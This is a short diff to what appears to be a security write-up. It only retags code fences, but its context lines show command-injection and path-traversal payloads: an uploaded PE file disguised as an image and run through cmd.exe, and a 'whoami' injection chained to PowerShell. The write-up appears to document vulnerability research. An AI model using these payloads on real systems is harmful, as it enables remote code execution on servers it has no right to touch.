@@ -58,7 +58,7 @@ cmd.exe /c "ping 127.0.0.1 -n 1 /../../../../../xampp/tmp/cmd.png"
 
 ### Chain w/ File Upload for Full RCE
 
-```
+```text
 1. Upload PE executable as image (payload.png) to known server path
 2. Path traversal arg pointing to upload: ip=127.0.0.1/../../../uploads/payload.png
 3. cmd.exe executes PE file with full command line as arguments
@@ -102,7 +102,7 @@ Event ID 1.
 
 **POC:** PowerShell LOLBin chain to exec `whoami`:
 
-```
+```text
 ip=127.0.0.1 ;whoami; /../../../../../windows/system32/WindowsPowerShell/v1.0/POWERSHELL.EXE
 ```
 
